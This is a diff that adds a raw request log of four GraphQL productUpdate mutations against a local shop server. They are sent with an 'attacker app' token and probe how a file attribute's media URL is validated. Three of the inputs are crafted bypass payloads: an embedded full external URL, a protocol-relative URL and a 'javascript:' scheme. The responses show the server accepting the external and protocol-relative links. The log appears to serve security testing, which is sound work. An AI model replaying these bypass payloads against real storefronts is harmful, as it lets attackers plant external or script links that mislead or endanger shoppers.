@@ -1,0 +1,48 @@
+
+>>> POST /graphql/ (Authorization: Bearer <attacker app>)
+{
+  "query": "mutation($id:ID!,$a:ID!,$v:String){productUpdate(id:$id,input:{attributes:[{id:$a,file:$v}]}){product{attributes{attribute{slug} values{file{url}}}} errors{field message code}}}",
+  "variables": {
+    "id": "UHJvZHVjdDoxNjU=",
+    "a": "QXR0cmlidXRlOjc1",
+    "v": "http://localhost:8000/media/https://example.invalid/p4host.pdf"
+  }
+}
+<<< HTTP 200 (140 ms)
+{"data":{"productUpdate":{"product":{"attributes":[{"attribute":{"slug":"phase4-plaintext"},"values":[{"file":null}]},{"attribute":{"slug":"phase4-richtext"},"values":[{"file":null}]},{"attribute":{"slug":"phase4-file"},"values":[{"file":{"url":"https://example.invalid/p4host.pdf"}}]}]},"errors":[]}},"extensions":{"cost":{"requestedQueryCost":3,"maximumAvailable":50000}}}
+
+>>> POST /graphql/ (Authorization: Bearer <attacker app>)
+{
+  "query": "mutation($id:ID!,$a:ID!,$v:String){productUpdate(id:$id,input:{attributes:[{id:$a,file:$v}]}){product{attributes{attribute{slug} values{file{url}}}} errors{field message code}}}",
+  "variables": {
+    "id": "UHJvZHVjdDoxNjU=",
+    "a": "QXR0cmlidXRlOjc1",
+    "v": "http://localhost:8000/media///example.invalid/p4host.pdf"
+  }
+}
+<<< HTTP 200 (116 ms)
+{"data":{"productUpdate":{"product":{"attributes":[{"attribute":{"slug":"phase4-plaintext"},"values":[{"file":null}]},{"attribute":{"slug":"phase4-richtext"},"values":[{"file":null}]},{"attribute":{"slug":"phase4-file"},"values":[{"file":{"url":"//example.invalid/p4host.pdf"}}]}]},"errors":[]}},"extensions":{"cost":{"requestedQueryCost":3,"maximumAvailable":50000}}}
+
+>>> POST /graphql/ (Authorization: Bearer <attacker app>)
+{
+  "query": "mutation($id:ID!,$a:ID!,$v:String){productUpdate(id:$id,input:{attributes:[{id:$a,file:$v}]}){product{attributes{attribute{slug} values{file{url}}}} errors{field message code}}}",
+  "variables": {
+    "id": "UHJvZHVjdDoxNjU=",
+    "a": "QXR0cmlidXRlOjc1",
+    "v": "http://localhost:8000/media/javascript:void(0)"
+  }
+}
+<<< HTTP 200 (92 ms)
+{"data":{"productUpdate":{"product":{"attributes":[{"attribute":{"slug":"phase4-plaintext"},"values":[{"file":null}]},{"attribute":{"slug":"phase4-richtext"},"values":[{"file":null}]},{"attribute":{"slug":"phase4-file"},"values":[{"file":{"url":"http://localhost:8000/media/javascript%3Avoid(0)"}}]}]},"errors":[]}},"extensions":{"cost":{"requestedQueryCost":3,"maximumAvailable":50000}}}
+
+>>> POST /graphql/ (Authorization: Bearer <attacker app>)
+{
+  "query": "mutation($id:ID!,$a:ID!,$v:String){productUpdate(id:$id,input:{attributes:[{id:$a,file:$v}]}){product{attributes{attribute{slug} values{file{url}}}} errors{field message code}}}",
+  "variables": {
+    "id": "UHJvZHVjdDoxNjU=",
+    "a": "QXR0cmlidXRlOjc1",
+    "v": "http://localhost:8000/media/file_upload/probe.pdf"
+  }
+}
+<<< HTTP 200 (89 ms)
+{"data":{"productUpdate":{"product":{"attributes":[{"attribute":{"slug":"phase4-plaintext"},"values":[{"file":null}]},{"attribute":{"slug":"phase4-richtext"},"values":[{"file":null}]},{"attribute":{"slug":"phase4-file"},"values":[{"file":{"url":"http://localhost:8000/media/file_upload/probe.pdf"}}]}]},"errors":[]}},"extensions":{"cost":{"requestedQueryCost":3,"maximumAvailable":50000}}}
